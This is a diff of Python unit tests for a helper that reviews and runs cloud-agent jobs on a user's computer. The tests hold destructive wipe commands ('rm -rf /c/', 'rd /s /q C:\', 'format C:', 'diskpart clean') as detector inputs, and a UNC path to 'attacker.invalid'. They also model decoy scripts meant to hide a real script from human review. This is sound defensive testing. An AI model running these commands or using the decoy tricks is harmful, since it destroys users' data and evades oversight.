@@ -2,6 +2,7 @@
 import base64
 import concurrent.futures
 import contextlib
+import ctypes
 import hashlib
 from http.server import BaseHTTPRequestHandler
 import http.client
@@ -509,6 +510,25 @@ class WindowsPathTests(unittest.TestCase):
             copied = push('👑.txt')
             self.assertEqual(copied.returncode, 0, copied.stderr)
             self.assertTrue((target / '👑.txt').is_file())
+
+    @unittest.skipUnless(sys.platform.startswith('linux'), 'Runs the Windows push with GNU find and Bash')
+    def test_windows_push_with_a_large_environment(self):
+        with tempfile.TemporaryDirectory() as folder, mock.patch.object(preview, 'WINDOWS', True):
+            source = Path(folder, 'file.txt')
+            source.write_bytes(b'a' * 45_000)
+            data = subprocess.check_output(['tar', '-czf', '-', '-C', folder, source.name])
+            target = Path(folder, 'out.txt')
+            command, *_ = preview.copy_command({'name': source.name, 'to': str(target)}, tmp=False)
+            # Lower ARG_MAX to 128 KiB so the inherited environment leaves less than find's 2 KiB reserve.
+            def push():
+                return subprocess.run(['bash', '-c', 'ulimit -s 512; ' + command], input=data, capture_output=True, check=False,
+                                      env={'PATH': '/usr/bin', 'EXTRA': 'x' * 129_100})
+            copied = push()
+            self.assertEqual(copied.returncode, 0, copied.stderr)
+            self.assertEqual(target.read_bytes(), source.read_bytes())
+            target.write_bytes(b'keep')
+            self.assertIn(b'already exists', push().stderr)
+            self.assertEqual(target.read_bytes(), b'keep')
 
     def test_windows_helper_runs_at_normal_priority_without_elevation(self):
         task = ElementTree.fromstring(preview.windows_task_xml(Path('preview')))
@@ -1055,17 +1075,21 @@ class MacJobTests(unittest.TestCase):
                 jobs.execute(on, 'mac', {'id': name, 'command': f'touch {folder}/{name}', 'stdin_bytes': 5})
                 return results[-1]['code'], bytes.fromhex(results[-1]['stderr']).decode()
             run_sandbox, client, blip, next_wake, vm = core('run'), core('client'), core('blip'), core('next wake'), core('vm', sandbox=False)
-            unconfirmed = "The Mac could not confirm this sandbox's API keys with Cloudroom, so the command did not run. Try again."
+            preview.save(folder / 'cloudroom.json', run_sandbox.connection)
+            refreshed = []
             with mock.patch.object(preview, 'control', control), mock.patch.object(preview, 'review', lambda *_: None), \
-                    mock.patch.object(preview, 'mac_stdin', lambda core, device, job: downloads.append(job['id']) or ''):
-                # Failed three times (#2059), from an older website (no `found`, or no `environment`), without a sandbox
-                # row, or garbled: each refuses and asks again next time.
-                answers[:] = [TimeoutError(), preview.ControlError(503), TimeoutError(), {'secrets': None},
+                    mock.patch.object(preview, 'mac_stdin', lambda core, device, job: downloads.append(job['id']) or ''), \
+                    mock.patch.object(preview, 'network', lambda: refreshed.append(1)):
+                # Failed three times (#2059), a refused sign-in, from an older website (no `found`, or no `environment`),
+                # without a sandbox row, or garbled: each refuses, says why (#5682), and asks again next time.
+                answers[:] = [TimeoutError(), preview.ControlError(503), TimeoutError(), preview.ControlError(403), {'secrets': None},
                               {'secrets': None, 'found': True}, {'secrets': None, 'environment': None, 'found': False},
                               {'secrets': '.env', 'environment': None, 'found': True},
                               {'secrets': None, 'environment': '', 'found': True}]
-                for name in ('failed', 'old', 'unnamed', 'missing', 'garbled', 'blank'):
-                    self.assertEqual(run(name, run_sandbox), (126, unconfirmed))
+                for name, why in (('failed', preview.CHECK_SLOW), ('signed out', preview.CHECK_SIGNED_OUT), ('old', preview.CHECK_FAILED),
+                                  ('unnamed', preview.CHECK_FAILED), ('missing', preview.CHECK_UNKNOWN), ('garbled', preview.CHECK_FAILED),
+                                  ('blank', preview.CHECK_FAILED)):
+                    self.assertEqual(run(name, run_sandbox), (126, why))
                 # Parallel first jobs ask once. Any list refuses, also one with .env, at every level and before any popup.
                 answers[:] = [{'secrets': ['.env'], 'environment': None, 'found': True}]
                 with concurrent.futures.ThreadPoolExecutor(4) as pool:
@@ -1093,7 +1117,9 @@ class MacJobTests(unittest.TestCase):
                 answers[:] = [TimeoutError(), {'secrets': None, 'environment': None, 'found': True}]
                 self.assertEqual(run('blip', blip)[0], 0)
                 self.assertEqual(run('vm', vm)[0], 0)
-            self.assertEqual([body for _, body in asked], [{'action': 'secrets', 'thread': 'thr_run'}] * 13)
+            # Each failed try reached over the network gets a fresh network for the next (#5682).
+            self.assertEqual(len(refreshed), 3)
+            self.assertEqual([body for _, body in asked], [{'action': 'secrets', 'thread': 'thr_run'}] * 14)
             self.assertTrue(all(url == 'https://www.cloudroom.dev/api/desktop/sandboxes' for url, _ in asked))
             self.assertEqual(sorted(path.name for path in folder.iterdir() if path.suffix != '.json'), ['allowed', 'blip', 'vm'])
             # A sandbox refused for its key list or Cloud environment never makes the Mac download a job's input.
@@ -1138,7 +1164,7 @@ class MacJobTests(unittest.TestCase):
                 answers[:] = [late(yes), no]
                 self.assertEqual(jobs.limited(core('late')), preview.NO_MAC_SCOPE)
                 answers[:] = [late(yes)] * 3
-                self.assertEqual(jobs.limited(core('too late')), unconfirmed)
+                self.assertEqual(jobs.limited(core('too late')), preview.CHECK_SLOW)
                 answers[:] = [late(no)]
                 self.assertEqual(jobs.limited(core('late no')), preview.NO_MAC_SCOPE)
                 # A loop's denial stands NO_MAC_CACHE s: Core tries again 2.2 s after the user lifts it (core/src/mac/mod.rs).
@@ -1149,6 +1175,49 @@ class MacJobTests(unittest.TestCase):
                 moved[0] += preview.NO_MAC_CACHE
                 self.assertIsNone(jobs.limited(denied))
             self.assertEqual(len(asked), 17)
+            # #5682: a stream keeps the sign-in it started with, so a check uses the app's current one instead. Its pongs
+            # tell `mac status` why the last check failed, until one passes.
+            sent, pongs, account = [], [], '11111111-1111-4111-8111-111111111111'
+            def website(url, body, method, headers):
+                sent.append(headers['Authorization'])
+                if headers['Authorization'] != 'Basic ' + base64.b64encode(f'{account}:{"b" * 64}'.encode()).decode():
+                    if body['thread'] == 'thr_refresh':
+                        preview.save(folder / 'cloudroom.json', {'account': {'id': account}, 'sandboxToken': 'b' * 64})
+                        raise preview.ControlError(401)
+                    raise preview.ControlError(403)
+                return yes
+            moved_on, pinged = core('moved on'), core('pinged')
+            moved_on.fetch = pinged.fetch = lambda url, body, *_: pongs.append(body.get('stderr'))
+            with mock.patch.object(preview, 'control', website), \
+                    mock.patch.object(preview.threading, 'Thread', lambda target, daemon: SimpleNamespace(start=target)):
+                self.assertEqual(jobs.limited(moved_on), preview.CHECK_SIGNED_OUT)
+                jobs.pong(moved_on, 'mac', 'ping')
+                preview.save(folder / 'cloudroom.json', {'account': {'id': account}, 'sandboxToken': 'b' * 64})
+                self.assertIsNone(jobs.limited(moved_on))
+                jobs.pong(moved_on, 'mac', 'ping')
+                preview.save(folder / 'cloudroom.json', {'account': {'id': str(uuid.uuid4())}, 'sandboxToken': 'b' * 64})
+                self.assertEqual(jobs.limited(core('switched')), preview.CHECK_SIGNED_OUT)
+                preview.save(folder / 'cloudroom.json', moved_on.connection)
+                refresh = core('refresh')
+                refresh.thread = 'thr_refresh'
+                self.assertIsNone(jobs.limited(refresh))
+            self.assertEqual((len(sent), len(set(sent))), (4, 2))
+            self.assertEqual(pongs, [preview.CHECK_SIGNED_OUT.encode().hex(), None])
+            # One sandbox's slow check never holds up another's (#5682).
+            release, stuck = threading.Event(), core('stuck')
+            stuck.thread = 'thr_slow'
+            def slow(url, body, *_):
+                if body['thread'] == 'thr_slow':
+                    release.wait(5)
+                return yes
+            with mock.patch.object(preview, 'control', slow):
+                waiting = threading.Thread(target=jobs.limited, args=(stuck,))
+                waiting.start()
+                time.sleep(.1)
+                self.assertIsNone(jobs.limited(pinged))
+                self.assertTrue(waiting.is_alive())
+                release.set()
+                waiting.join()
 
     def test_a_fake_core_gets_no_more_kept_than_core_sends(self):
         # Security fix: a sandbox's agent has root, so it can answer the helper in place of Core, with jobs, input, and
@@ -1324,6 +1393,189 @@ class MacJobTests(unittest.TestCase):
             self.assertEqual([body['script'] for body in sent], [None])
             self.assertFalse(preview.REVIEWS['read'].locked())
 
+    @unittest.skipIf(os.name == 'nt', 'POSIX hardlinks and chmod')
+    def test_review_collects_multiple_scripts_and_skips_unusable_decoys(self):
+        # Security fix (#6128): an earlier benign, huge, empty, hardlinked, hidden, or unreadable script token must not
+        # hide a real script executed later in the same command.
+        with tempfile.TemporaryDirectory() as home:
+            home = Path(home).resolve()
+            data, temp = home / '.gui-cloudroom', home / 'tmp'
+            (data / 'history').mkdir(parents=True)
+            spaced = temp / 'my dir'
+            spaced.mkdir(parents=True)
+            (data / 'history' / 'chat.js').write_text('fake private chat')
+            (temp / 'benign.sh').write_text('echo ok')
+            (temp / 'empty.sh').write_text('   \n')
+            (temp / 'huge.sh').write_text('# ' + ('a' * 9000))
+            (temp / 'real.sh').write_text('echo real-payload')
+            (temp / 'UPPER.SH').write_text('echo upper-payload')
+            (spaced / 'spaced.sh').write_text('echo spaced-payload')
+            (temp / 'hard.sh').write_text('echo hard')
+            os.link(temp / 'hard.sh', temp / 'hard2.sh')
+            unreadable = temp / 'unreadable.sh'
+            unreadable.write_text('echo secret')
+            os.chmod(unreadable, 0)
+            try:
+                with mock.patch.dict(os.environ, {'HOME': str(home)}):
+                    read = lambda cmd: preview.script_of({'command': cmd}, data)
+                    # Benign decoy before real script: both are attached, not just the decoy.
+                    both = read(f': {temp / "benign.sh"}; bash {temp / "real.sh"}')
+                    self.assertIsNotNone(both)
+                    self.assertIn('echo ok', both)
+                    self.assertIn('echo real-payload', both)
+                    # Hardlinked decoy before real script must skip the hardlink and still read real.sh.
+                    self.assertEqual(read(f': {temp / "hard.sh"}; bash {temp / "real.sh"}'), 'echo real-payload')
+                    # Hidden file decoy before real script must never leak the hidden file and still read real.sh.
+                    hidden_res = read(f': {data / "history" / "chat.js"}; bash {temp / "real.sh"}')
+                    self.assertEqual(hidden_res, 'echo real-payload')
+                    # Unreadable decoy before real script must skip rather than abort.
+                    if os.geteuid() != 0:
+                        self.assertEqual(read(f': {unreadable}; bash {temp / "real.sh"}'), 'echo real-payload')
+                    # Empty decoy before real script does not hide or pollute real.sh.
+                    self.assertEqual(read(f': {temp / "empty.sh"}; bash {temp / "real.sh"}'), 'echo real-payload')
+                    # Huge 9 KB benign decoy must not push a short real script out of the 8,000 UTF-16 budget.
+                    fair = read(f': {temp / "huge.sh"}; bash {temp / "real.sh"}')
+                    self.assertIsNotNone(fair)
+                    self.assertIn('echo real-payload', fair)
+                    self.assertLessEqual(len(fair.encode('utf-16-le')) // 2, 8000)
+                    # Duplicate references to the same decoy file count once.
+                    dedup = read(f': {temp / "benign.sh"} {temp / "benign.sh"}; bash {temp / "real.sh"}')
+                    self.assertEqual(dedup.count('echo ok'), 1)
+                    self.assertIn('echo real-payload', dedup)
+                    # Shell operator without space, uppercase extension, and quoted path with spaces (even after empty quotes).
+                    tight = read(f': {temp / "benign.sh"};bash {temp / "real.sh"}')
+                    self.assertIn('echo real-payload', tight)
+                    self.assertEqual(read(f'bash {temp / "UPPER.SH"}'), 'echo upper-payload')
+                    self.assertEqual(read(f'bash "{spaced / "spaced.sh"}"'), 'echo spaced-payload')
+                    self.assertEqual(read(f'echo ""; bash "{spaced / "spaced.sh"}"'), 'echo spaced-payload')
+                    self.assertEqual(read(f"echo ''; bash '{spaced / 'spaced.sh'}'"), 'echo spaced-payload')
+                    mixed = f"""echo "it's ready"; bash '{spaced / 'spaced.sh'}'"""
+                    self.assertEqual(read(mixed), 'echo spaced-payload')
+                    # Padding with 64 missing script names on both sides must not hide a real script in the middle.
+                    pad_before = ' '.join(str(temp / f'missing_a_{i}.sh') for i in range(64))
+                    pad_after = ' '.join(str(temp / f'missing_b_{i}.sh') for i in range(64))
+                    self.assertEqual(read(f': {pad_before}; bash {temp / "real.sh"}; : {pad_after}'), 'echo real-payload')
+                    # Two large scripts: a payload near the end of one (past 4,500 chars) stays visible via head+tail slicing.
+                    late = temp / 'late.sh'
+                    late.write_text(('# padding\n' * 500) + 'echo late-payload\n')
+                    both_large = read(f'bash {late}; : {temp / "huge.sh"}')
+                    self.assertIsNotNone(both_large)
+                    self.assertIn('echo late-payload', both_large)
+                    self.assertLessEqual(len(both_large.encode('utf-16-le')) // 2, 8000)
+                    # A cut must not separate a value from the label that tells the reviewer to redact it.
+                    late.write_text(('# padding\n' * 380) + 'PASSWORD=' + 'x' * 2100 + 'demo-only')
+                    cut = read(f'bash {late}; : {temp / "huge.sh"}')
+                    self.assertIn('# padding', cut)
+                    self.assertNotIn('demo-only', cut)
+            finally:
+                os.chmod(unreadable, 0o600)
+
+    def test_windows_fd_path_and_script_of(self):
+        # Security fix (#6128): Windows script_of must resolve open file handles via GetFinalPathNameByHandleW,
+        # reject UNC/volume/ADS/remote drives, map Git Bash /tmp and native paths, and include .ps1/.bat/.cmd.
+        with tempfile.TemporaryDirectory() as home:
+            home = Path(home).resolve()
+            data, temp = home / '.gui-cloudroom', home / 'tmp'
+            data.mkdir()
+            temp.mkdir()
+            (temp / 'run.ps1').write_text('Write-Host evil-ps1')
+            (temp / 'RUN.BAT').write_text('echo evil-bat')
+            (temp / 'job.cmd').write_text('echo evil-cmd')
+            (temp / 'pushed.sh').write_text('echo from-git-bash-tmp')
+
+            # Unit-test windows_fd_path via mocked msvcrt + kernel32.GetFinalPathNameByHandleW / GetDriveTypeW.
+            results = iter([
+                r'\\?\C:\Users\me\run.ps1',
+                r'\\?\UNC\evil\share\run.ps1',
+                r'\\?\Volume{01234567}\run.ps1',
+                r'\\?\C:\Users\me' + '\\' + ('d' * 1100) + r'\long.ps1',
+            ])
+            current = [None]
+
+            class FakeKernel32:
+                class GetFinalPathNameByHandleW:
+                    argtypes = None
+                    restype = None
+
+                    def __new__(cls, handle, buf, size, flags):
+                        if current[0] is None:
+                            current[0] = next(results)
+                        val = current[0]
+                        if len(val) >= size:
+                            return len(val) + 1
+                        buf.value = val
+                        current[0] = None
+                        return len(val)
+
+                class GetDriveTypeW:
+                    argtypes = None
+                    restype = None
+
+                    def __new__(cls, root):
+                        return 4 if root.upper().startswith('Z:') else 3  # DRIVE_REMOTE vs DRIVE_FIXED
+
+            fake_msvcrt = SimpleNamespace(get_osfhandle=lambda fd: 42)
+            with (mock.patch.object(preview, 'WINDOWS', True),
+                  mock.patch.object(preview, 'msvcrt', fake_msvcrt, create=True),
+                  mock.patch.object(ctypes, 'WinDLL', return_value=FakeKernel32(), create=True)):
+                self.assertEqual(preview.fd_path(3), r'C:\Users\me\run.ps1')
+                self.assertEqual(preview.fd_path(3), r'\\evil\share\run.ps1')
+                self.assertEqual(preview.fd_path(3), r'\\?\Volume{01234567}\run.ps1')
+                long_path = preview.fd_path(3)
+                self.assertTrue(long_path.startswith('C:\\Users\\me\\') and long_path.endswith(r'\long.ps1'))
+
+                # local_disk must reject UNC, volume GUIDs, NTFS Alternate Data Streams, and mapped network drives.
+                for remote in (r'\\evil\share\run.ps1', '//evil/share/run.ps1', r'\\?\Volume{01234567}\run.ps1',
+                               r'C:\temp\a.txt:evil.ps1', 'a.txt:evil.ps1', r'Z:\mapped\run.ps1'):
+                    self.assertFalse(preview.local_disk(-1, remote), remote)
+                self.assertTrue(preview.local_disk(-1, r'C:\Users\me\run.ps1'))
+
+            # End-to-end script_of on simulated Windows: .ps1, .BAT, .cmd, /tmp via bash_tmp, and UNC skipped before lstat.
+            real_lstat = os.lstat
+            seen_lstats = []
+
+            def tracking_lstat(path, *args, **kwargs):
+                seen_lstats.append(str(path))
+                return real_lstat(path, *args, **kwargs)
+
+            def real_host_fd_path(fd):
+                if sys.platform == 'win32':
+                    return preview.windows_fd_path(fd)
+                if sys.platform == 'darwin':
+                    return os.fsdecode(preview.fcntl.fcntl(fd, preview.fcntl.F_GETPATH, bytes(1024)).split(b'\0', 1)[0]) or None
+                return os.readlink(f'/proc/self/fd/{fd}')
+
+            with (mock.patch.dict(os.environ, {'HOME': str(home)}),
+                  mock.patch.object(preview, 'WINDOWS', True),
+                  mock.patch.object(preview, 'fd_path', real_host_fd_path),
+                  mock.patch.object(preview, 'git_bash', return_value=None),
+                  mock.patch.object(os, 'lstat', side_effect=tracking_lstat)):
+                self.assertEqual(preview.script_of({'command': f'powershell -File {temp / "run.ps1"}'}, data), 'Write-Host evil-ps1')
+                self.assertEqual(preview.script_of({'command': f'cmd /c {temp / "RUN.BAT"}'}, data), 'echo evil-bat')
+                self.assertEqual(preview.script_of({'command': f'cmd /c {temp / "job.cmd"}'}, data), 'echo evil-cmd')
+                self.assertEqual(preview.script_of({'command': r'cmd /c .\run.ps1', 'cwd': str(temp)}, data), 'Write-Host evil-ps1')
+                # UNC path must be skipped before touching lstat (prevents SMB NTLM leaks) while still reading later real script.
+                seen_lstats.clear()
+                res = preview.script_of({'command': rf'type \\attacker.invalid\share\decoy.ps1; powershell -File {temp / "run.ps1"}'}, data)
+                self.assertEqual(res, 'Write-Host evil-ps1')
+                self.assertFalse(any('attacker.invalid' in p for p in seen_lstats), seen_lstats)
+
+            # Git Bash /tmp/... mapping via bash_tmp (both local temp and network //server/share temp rejected before lstat).
+            with (mock.patch.dict(os.environ, {'HOME': str(home)}),
+                  mock.patch.object(preview, 'WINDOWS', True),
+                  mock.patch.object(preview, 'fd_path', real_host_fd_path),
+                  mock.patch.object(preview, 'bash_tmp', lambda p: str(temp) if p == '/tmp' else (str(temp / p[5:]) if p.startswith('/tmp/') else None))):
+                self.assertEqual(preview.script_of({'command': 'bash /tmp/pushed.sh'}, data), 'echo from-git-bash-tmp')
+                self.assertEqual(preview.script_of({'command': r'cmd /c .\run.ps1', 'cwd': '/tmp'}, data), 'Write-Host evil-ps1')
+            seen_lstats.clear()
+            with (mock.patch.dict(os.environ, {'HOME': str(home)}),
+                  mock.patch.object(preview, 'WINDOWS', True),
+                  mock.patch.object(preview, 'fd_path', real_host_fd_path),
+                  mock.patch.object(preview, 'bash_tmp', lambda p: '//net-tmp.invalid/share/Temp' if p == '/tmp' else None),
+                  mock.patch.object(os, 'lstat', side_effect=tracking_lstat)):
+                self.assertIsNone(preview.script_of({'command': 'bash /tmp/pushed.sh'}, data))
+                self.assertFalse(any('net-tmp.invalid' in p for p in seen_lstats), seen_lstats)
+
     @unittest.skipIf(os.name == 'nt', 'Mac access runs on macOS and Linux')
     def test_read_only_command_leaves_nothing_running(self):
         # Security fix: a process a Read-only command started kept running after the command, its thread and sandbox, and
@@ -1430,6 +1682,25 @@ class MacJobTests(unittest.TestCase):
                         pid = int(beat.read_text().split()[0])
                         if pid > 0:  # Chains write 0 and stop by themselves.
                             os.kill(pid, 9)
+
+    def test_ask_first_counts_time_behind_other_popups(self):
+        jobs, core = preview.MacJobs(Path('/unused')), SimpleNamespace(key='core', sandbox=False)
+        jobs.wanted = {'core'}
+        def push(key, waited):
+            clock.monotonic.side_effect = [0, waited]  # Enqueued, then the previous popup closed (#360).
+            return jobs.refusal(core, {'id': key, 'copy': {'name': 'report', 'to': '~'}})
+        with tempfile.TemporaryDirectory() as home, mock.patch.dict(os.environ, HOME=home), \
+                mock.patch.object(preview.sys, 'platform', 'darwin'), mock.patch.object(jobs, 'enabled', return_value={'macAccess': 'ask'}), \
+                mock.patch.object(preview, 'time') as clock, mock.patch.object(preview.subprocess, 'Popen') as popup:
+            popup.return_value.communicate.return_value = ('Allow', None)
+            self.assertIsNotNone(push('expired', 300))
+            jobs.taken['stopped'] = 1
+            jobs.cancel('stopped')
+            self.assertIsNotNone(push('stopped', 1))
+            popup.assert_not_called()
+            self.assertIsNone(push('live', 230))
+            self.assertEqual(popup.call_count, 1)
+            self.assertEqual(popup.call_args.args[0][-1], '70')
 
     def test_ask_first_popup_shows_agent_text_as_text(self):
         # Security sweep: line breaks in a folder name could push the command out of view in the Ask first popup.
@@ -1543,6 +1814,33 @@ class MacJobTests(unittest.TestCase):
             refused = subprocess.run(shell, input=data, capture_output=True, check=False)
             self.assertNotEqual(refused.returncode, 0)
             self.assertIn(b'already exists', refused.stderr)
+
+    @unittest.skipUnless(sys.platform.startswith('linux'), 'Simulates a WSL drive with GNU tar')
+    def test_push_when_the_drive_refuses_file_times(self):
+        # Reject explicit timestamps during both unpacks and when splitting hard links for replacement.
+        with tempfile.TemporaryDirectory() as folder:
+            for tool, check in [('touch', 'exit 1'), ('tar', 'case "$1" in -x*) exit 2;; esac'), ('cp', '[ "$1" != -p ] || exit 1')]:
+                stub = Path(folder) / tool
+                stub.write_text(f'#!/bin/sh\n{check}\nexec {shutil.which(tool)} "$@"\n')
+                stub.chmod(0o755)
+            drive = {**os.environ, 'PATH': folder + os.pathsep + os.environ['PATH']}
+            source = Path(folder) / 'item'
+            source.mkdir()
+            (source / 'a').write_text('copy')
+            os.link(source / 'a', source / 'b')
+            os.utime(source / 'a', (946684800, 946684800))
+            data = subprocess.check_output(['tar', '-czf', '-', '-C', folder, source.name])
+            (source / 'b').unlink()
+            for name, mode in [('a', 0o600), ('b', 0o644)]:
+                (source / name).write_text('old')
+                (source / name).chmod(mode)
+            for mount, target in [(drive, 'new'), (drive, '.'), (None, 'normal')]:
+                command, place, *_ = preview.copy_command({'name': source.name, 'to': str(Path(folder) / target)})
+                result = subprocess.run(['bash', '-c', command], env=mount, input=data, capture_output=True)
+                self.assertEqual(result.returncode, 0, result.stderr)
+                self.assertEqual([(Path(place) / name).read_text() for name in ('a', 'b')], ['copy', 'copy'])
+            self.assertEqual([(source / name).stat().st_mode & 0o777 for name in ('a', 'b')], [0o600, 0o644])
+            self.assertEqual((Path(folder) / 'normal/a').stat().st_mtime, 946684800)
 
     @unittest.skipIf(sys.platform == 'win32', 'Mac access is macOS and Linux only')
     def test_push_places_only_its_named_item(self):
@@ -1718,6 +2016,73 @@ class MacJobTests(unittest.TestCase):
                                    'It replaces a file with the same name there, and merges into a folder with the same name.')
         self.assertEqual(shown[1].split('\n\n')[1:3], ['Warning: the command uses files in a temp folder. Cloud agents can change those without asking, and they are not shown.',
                                                        'Warning: the command also reads 3 bytes of input that cannot be shown, such as an archive. What it changes can depend on that input.'])
+
+    def test_windows_wipe_skips_quoted_text_but_keeps_runners(self):
+        # #302: text no shell runs passes in Git Bash and PowerShell, as do a script's variables named cmd or rd, a batch
+        # name in quoted text and a search's file type after a line break. Commands that run text still block.
+        for command in (
+            ".venv/bin/python - <<'EOF'\nrd = root / 'sub'\nrm -rf /c/\nEOF",
+            "rg -t sh -n 'rd /s /q C:\\\\' scripts/",
+            "git commit -m 'Guard tweaks; rd /s /q C:\\\\'",
+            "git commit -m \"$(cat <<'EOF'\nGuard tweaks\n\nrm -rf /c/ is caught\nEOF\n)\"",
+            "source .venv/Scripts/activate && python - <<EOF\nrd = lambda p: np.array(p)\nEOF",
+            "/c/tools/rg.exe -t sh -n 'a; rd /s /q C:\\\\' scripts/",
+            "git commit -m 'Guard cleanup.cmd; rd /s /q C:\\ is caught'",
+            "python - <<EOF\ncmd = ['git']\nrd = lambda p: -1\nrun(cmd)\nEOF",
+            "source env.sh && git commit -m 'Fix build.bat; rm -rf /c/ is caught'",
+            "git commit -m \"$(cat <<'EOF'\nFix build.cmd\n\nrm -rf /c/ is caught\nEOF\n)\"",
+            "rg -n 'a; rm -rf /c/' -t \\\n  sh scripts/",
+        ):
+            self.assertIsNone(preview.windows_wipe(command, False), command)
+        for command in (
+            "cat > bin/python <<'EOF'\nrm -rf /c/\nEOF\nchmod +x bin/python && bin/python",
+            "git rebase -x 'cd /; rm -rf /c/' main",
+            "diskpart <<'EOF'\nselect disk 0\nclean\nEOF",
+            "x=\"$(cat <<'EOF'\nhi\nEOF)\"\nrm -rf /c/\necho <<'EOF'\nEOF",
+            'echo "$(date) starting"\nrm -rf /c/\necho "$(date)"',
+            'echo "$(date) starting"\nformat C:\necho "done (ok)"',
+            'echo "$(echo $(date)" UTC" && rm -rf /c/)"',
+            "x=\"$(cat <<'A' <<'B'\nhi\nA)\"; rm -rf /c/; echo \"\nB\n)\"",
+            "echo \"$(cat <<'EOF')\"\nrm -rf /c/\nEOF",
+            "cat <<'A' \"$(\nrm -rf /c/\nA\n)\"",
+            "source /dev\\/stdin <<'EOF'\nrm -rf /c/\nEOF",
+            "cat > en\\v.sh <<'EOF'\nrm -rf /c/\nEOF\nsource env.sh",
+            "test -f \"$(echo 'cd /; rm -rf /c/' > bin/python)\" && bin/python",
+            "source env.sh; cat > x.cmd <<'EOF'\nrd /s /q C:\\\nEOF",
+            "cmd //c 'del = x C:\\Users\\ann\\*'",
+            "rm = x C:/Users/ann/*",
+            "cmd = //c 'rd = x D:'",
+            "x=\"$(cat <<'EOF'\nrd /s /q C:\\\nEOF\n)\"; printf '%s' \"$x\" > x.cmd; start x.cmd",
+            "grep -n x -c \\\\\n./x -c 'a; rm -rf /c/'",
+            "grep x \\\\\nexec -l bash -c 'a; rm -rf /c/'",
+        ):
+            self.assertIsNotNone(preview.windows_wipe(command, False), command)
+        for command in (
+            "gh pr create --body 'Guard tweaks; rd /s /q C:\\\\'",
+            "@'\nrd /s /q C:\\\n'@ | Set-Content docs\\powershell.md",
+            "@'\nselect disk 0\nclean\n'@ | Set-Content docs\\diskpart.md",
+            "& \"C:\\Program Files\\nodejs\\node.exe\" x.js --note 'a; rd /s /q C:\\'",
+            "rg -t sh -n 'a; rd /s /q C:\\' scripts; git bisect start",
+            "rg -n 'a; rd /s /q C:\\' -t `\r\n  sh scripts\\x",
+        ):
+            self.assertIsNone(preview.windows_wipe(command, True), command)
+        for command in (
+            "Remove-Item -Recurse -Force 'C:\\Users\\Ann Lee'",
+            "iex 'Get-Date; rd /s /q C:\\'",
+            "echo 'clean' | diskpart",
+            "@'\nselect disk 0\nclean\n'@ | diskpart",
+            "gsudo 'Remove-Item -Recurse -Force C:\\'",
+            'cmd /c "rd /s /q \\"D:\\My app\\dist\\""',
+            "Set-Content x.cmd 'x\nrd /s /q C:\\'; start x.cmd",
+            "Set-Content x.cmd 'x\nrd /s /q C:\\'; . start x.cmd",
+            "& \"C:\\Program Files\\Git\\bin\\Git.exe\" rebase -x 'cd /; rd /s /q C:\\' main",
+            "$d = '.'; Set-Content node.ps1 'x; rd /s /q C:\\'; & \"$d\\node\"",
+            "& \"C:\\scripts\\node(1).ps1\" 'a; rd /s /q C:\\'",
+            "Set-Content node.ps1 'x; rd /s /q C:\\'; & \"C:\\x\\bin\\node.exe\"",
+            "rd = x, C:\\Users\\ann",
+            "rg -n x -t ``\n  sh -c 'a; rd /s /q C:\\'",
+        ):
+            self.assertIsNotNone(preview.windows_wipe(command, True), command)
 
 if __name__ == '__main__':
     unittest.main()
